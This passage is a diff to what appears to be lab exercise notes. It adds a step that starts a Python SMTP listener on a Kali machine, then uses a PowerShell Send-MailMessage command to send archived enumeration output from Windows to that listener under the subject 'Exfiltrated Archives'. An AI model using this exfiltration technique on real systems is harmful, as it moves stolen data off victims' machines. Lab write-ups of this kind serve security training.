@@ -364,6 +364,17 @@ print(f"SMTP server running, saving to {SAVE_DIR}")
 input("Press Enter to stop...\n")
 controller.stop()
 ```
+then start the listener
+```
+python3 /home/champuser/Desktop/smtp_receiver.py
+```
+On Windows, send the attachments using Powershell's Send-MailMessage
+
+```
+Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_out_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.39 -Port 25
+```
+
+ 
 
 
 
